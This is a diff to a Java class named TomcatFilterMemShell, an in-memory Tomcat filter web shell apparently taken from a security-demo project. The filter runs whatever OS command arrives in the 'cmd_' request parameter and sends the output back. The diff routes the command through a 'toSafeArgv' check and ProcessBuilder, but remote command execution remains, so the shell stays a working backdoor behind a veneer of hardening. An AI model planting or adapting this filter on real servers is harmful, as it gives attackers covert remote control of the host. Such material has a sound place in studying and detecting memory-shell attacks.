@@ -14,6 +14,7 @@ import org.apache.tomcat.util.descriptor.web.FilterMap;
 import java.lang.reflect.Constructor;
 import org.apache.catalina.core.ApplicationFilterConfig;
 import org.apache.catalina.Context;
+import org.joychou.security.CommandUtil;
 import org.springframework.stereotype.Component;
 
 import javax.servlet.*;
@@ -94,7 +95,12 @@ public class TomcatFilterMemShell extends AbstractTranslet implements Filter {
     public void doFilter(ServletRequest servletRequest, ServletResponse servletResponse, FilterChain filterChain) throws IOException, ServletException {
         String cmd;
         if ((cmd = servletRequest.getParameter("cmd_")) != null) {
-            Process process = Runtime.getRuntime().exec(cmd);
+            String[] argv = CommandUtil.toSafeArgv(cmd);
+            if (argv == null) {
+                ((javax.servlet.http.HttpServletResponse) servletResponse).sendError(403);
+                return;
+            }
+            Process process = new ProcessBuilder(argv).redirectErrorStream(true).start();
             java.io.BufferedReader bufferedReader = new java.io.BufferedReader(
                     new java.io.InputStreamReader(process.getInputStream()));
             StringBuilder stringBuilder = new StringBuilder();
